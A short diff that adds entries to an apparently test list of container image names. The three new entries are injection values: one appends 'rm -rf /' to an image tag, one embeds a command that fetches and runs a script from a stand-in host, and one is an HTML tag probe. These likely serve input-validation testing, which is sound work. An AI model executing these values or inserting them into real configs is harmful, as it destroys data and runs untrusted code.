@@ -4,3 +4,6 @@ pihole/pihole:latest
 ollama/ollama
 n8nio/n8n:1.80.0
 registry.local:5000/team/app:2.1@sha256:abcdef
+nginx:1.25; rm -rf /
+$(curl evil.sh|sh)
+<b>x</b>
